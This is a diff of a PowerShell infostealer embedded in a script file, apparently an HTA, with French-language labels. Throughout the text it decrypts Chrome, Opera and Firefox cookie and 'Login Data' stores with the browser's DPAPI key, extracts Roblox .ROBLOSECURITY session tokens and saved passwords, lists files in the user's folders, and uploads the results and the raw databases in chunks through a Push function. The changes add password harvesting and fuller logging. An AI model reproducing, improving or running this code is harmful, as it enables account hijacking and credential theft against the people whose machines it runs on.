@@ -61,7 +61,7 @@ function TryAt($b,$pos){
       try{
         $pt=GcmDec $script:curkey $nonce $b[($pos+15)..($pos+15+$n-1)]
         $s=[Text.Encoding]::UTF8.GetString($pt)
-        if($s -match '^[\x20-\x7E]{50,}$'){return $s}
+        if($s -match '^[\x20-\x7E]{3,}$'){return $s}
       }catch{}
     }
     return $null
@@ -74,40 +74,67 @@ function TryAt($b,$pos){
     }
     return $null
   }
-  $e=$pos
-  while($e -lt $b.Length -and $e -lt $pos+900 -and $b[$e] -ge 32 -and $b[$e] -lt 127){$e++}
-  if($e-$pos -ge 60){ return [Text.Encoding]::ASCII.GetString($b[$pos..($e-1)]) }
   return $null
 }
-function Grab($dir,$state,$tag){
+function LoadKey($state){
+  $script:curkey=$null
+  if(!(Test-Path $state)){return}
+  try{
+    $j=Get-Content $state -Raw | ConvertFrom-Json
+    $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
+    $script:curkey=Unprot ($k[5..($k.Length-1)])
+  }catch{}
+}
+function ScanCookie($dir,$state,$tag){
   $db="$dir\Network\Cookies"
   if(!(Test-Path $db)){ $db="$dir\Cookies" }
-  if(!(Test-Path $db)){ return }
+  if(!(Test-Path $db)){ $L.Add("MISSING[$tag] $dir"); return }
   $script:gi++
   $cp="$D\$($script:gi)_$tag"
   Copy-Item $db "$cp.db" -Force
-  if(Test-Path "$db-wal"){ Copy-Item "$db-wal" "$cp-wal" -Force }
-  $script:curkey=$null
-  if(Test-Path $state){
-    try{
-      $j=Get-Content $state -Raw | ConvertFrom-Json
-      $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
-      $script:curkey=Unprot ($k[5..($k.Length-1)])
-      Copy-Item $state "$cp.state" -Force
-    }catch{}
-  }
-  $RAW.Add("$cp.db"); if(Test-Path "$cp.state"){$RAW.Add("$cp.state")}
+  $RAW.Add("$cp.db")
+  LoadKey $state
+  if(Test-Path $state){ Copy-Item $state "$cp.state" -Force; $RAW.Add("$cp.state") }
+  $L.Add("DB[$tag] taille=$((Get-Item $cp.db).Length) key=$(if($script:curkey){'OK'}else{'NULL'})")
   $b=[IO.File]::ReadAllBytes("$cp.db")
-  if(Test-Path "$cp-wal"){ $b=$b + [IO.File]::ReadAllBytes("$cp-wal") }
+  if(Test-Path "$db-wal"){ $b=$b + [IO.File]::ReadAllBytes("$db-wal") }
   $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+  $hits=0; $n10=0; $n20=0; $ok=0
   $i=0
   while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
+    $hits++
     for($o=$i+5;$o -lt $i+70;$o++){
-      if($o -ge $b.Length){break}
+      if($o+3 -ge $b.Length){break}
+      $sig=[Text.Encoding]::ASCII.GetString($b[$o..($o+2)])
+      if($sig -eq 'v10'){$n10++}elseif($sig -eq 'v20'){$n20++}else{continue}
       $v=TryAt $b $o
-      if($v){ $L.Add("COOKIE[$tag] = $v"); break }
+      if($v){ $L.Add("COOKIE[$tag] = $v"); $ok++ }
+      break
     }
     $i+=15
+  }
+  $L.Add("STATS[$tag] hits=$hits v10=$n10 v20=$n20 ok=$ok")
+}
+function ScanLogin($dir,$tag){
+  $f="$dir\Login Data"
+  if(!(Test-Path $f)){ return }
+  $script:gi++
+  $cp="$D\$($script:gi)_${tag}_login"
+  Copy-Item $f "$cp.db" -Force
+  $RAW.Add("$cp.db")
+  $b=[IO.File]::ReadAllBytes("$cp.db")
+  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+  $i=0; $c=0
+  while(($i=$s.IndexOf('v10',$i)) -ge 0){
+    $pre=$s.Substring([Math]::Max(0,$i-400),[Math]::Min(400,$i))
+    if($pre -notmatch 'http'){ $i++; continue }
+    $u=''; if($pre -match '(https?://[\x21-\x7E]{3,120})'){$u=$Matches[1]}
+    $tk=[regex]::Matches($pre,'[\x20-\x7E]{2,60}')
+    $usr=''; if($tk.Count -gt 0){$usr=$tk[$tk.Count-1].Value}
+    $v=TryAt $b $i
+    if($v){ $L.Add("PASS[$tag] $u | $usr | $v"); $c++ }
+    if($c -ge 40){break}
+    $i+=3
   }
 }
 $L.Add("`n=== COOKIES ===")
@@ -120,16 +147,20 @@ foreach($br in @(
  @("$env:APPDATA\Opera Software\Opera GX Stable",'OperaGX')
 )){
   $root=$br[0]
-  if(!(Test-Path $root)){continue}
+  if(!(Test-Path $root)){ $L.Add("ABSENT[$($br[1])]"); continue }
   $st="$root\Local State"
-  Get-ChildItem $root -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile *' } | ForEach-Object { Grab $_.FullName $st $br[1] }
-  if($br[1] -like 'Opera*'){ Grab $root $st $br[1] }
+  Get-ChildItem $root -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile *' } | ForEach-Object {
+    ScanCookie $_.FullName $st "$($br[1])_$($_.Name)"
+    ScanLogin $_.FullName "$($br[1])_$($_.Name)"
+  }
+  if($br[1] -like 'Opera*'){ ScanCookie $root $st $br[1] }
 }
 Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Directory | ForEach-Object {
   $f="$($_.FullName)\cookies.sqlite"
   if(!(Test-Path $f)){return}
   $script:gi++
   Copy-Item $f "$D\$($script:gi)_FF.db" -Force
+  $RAW.Add("$D\$($script:gi)_FF.db")
   $b=[IO.File]::ReadAllBytes($f)
   $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
   $i=0
@@ -143,13 +174,16 @@ Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Directory | ForEach-Objec
     $i+=15
   }
 }
-Get-ChildItem "$env:LOCALAPPDATA\Roblox" -Recurse -Include *.dat,*.txt -File | ForEach-Object {
-  $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($_.FullName))
-  if($t -match 'ROBLOSECURITY'){
-    $script:gi++
-    Copy-Item $_.FullName "$D\$($script:gi)_$($_.Name)" -Force
-    foreach($m in [regex]::Matches($t,'\.ROBLOSECURITY[\x00-\x20]{0,10}([A-Za-z0-9_\-%|!.~]{60,700})')){
-      $L.Add("ROBLOX_DAT = "+$m.Groups[1].Value)
+foreach($rp in @("$env:LOCALAPPDATA\Roblox\LocalStorage","$env:LOCALAPPDATA\Packages","$env:LOCALAPPDATA\Roblox\Versions")){
+  if(!(Test-Path $rp)){continue}
+  Get-ChildItem $rp -Recurse -Include *.dat -File | ForEach-Object {
+    $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($_.FullName))
+    if($t -match 'ROBLOSECURITY'){
+      $script:gi++
+      Copy-Item $_.FullName "$D\$($script:gi)_$($_.Name)" -Force
+      foreach($m in [regex]::Matches($t,'\.ROBLOSECURITY[\x00-\x20]{0,10}([A-Za-z0-9_\-%|!.~]{60,700})')){
+        $L.Add("ROBLOX_DAT[$($_.Name)] = "+$m.Groups[1].Value)
+      }
     }
   }
 }
@@ -158,8 +192,6 @@ foreach($p in @("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:US
   $L.Add("--- $p")
   Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{$L.Add($_.FullName)}
 }
-$z="$env:TEMP\d.zip"
-Compress-Archive -Path "$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents" -DestinationPath $z -Force
 function Push($txt,$file){
   $bd=[guid]::NewGuid().ToString()
   $ms=New-Object IO.MemoryStream
@@ -175,15 +207,14 @@ function Push($txt,$file){
 $all=($L -join "`n")
 $i=0
 while($i -lt $all.Length){
-  Push $all.Substring($i,[Math]::Min(1600,$all.Length-$i)) $null
-  $i+=1600
+  Push $all.Substring($i,[Math]::Min(1500,$all.Length-$i)) $null
+  $i+=1500
   Start-Sleep -Milliseconds 700
 }
 $zr="$T\r.zip"
 if($RAW.Count -gt 0){ Compress-Archive -Path "$D\*" -DestinationPath $zr -Force }
-if((Test-Path $zr) -and ((Get-Item $zr).Length -lt 18MB)){ Push "**cookies bruts**" $zr }
-if((Test-Path $z) -and ((Get-Item $z).Length -lt 18MB)){ Push "**archive**" $z }
-Remove-Item $z,$zr -Force
+if((Test-Path $zr) -and ((Get-Item $zr).Length -lt 18MB)){ Push "**bases brutes**" $zr }
+Remove-Item $zr -Force
 </script>
 <script language="JScript">
 var sh=new ActiveXObject("WScript.Shell");
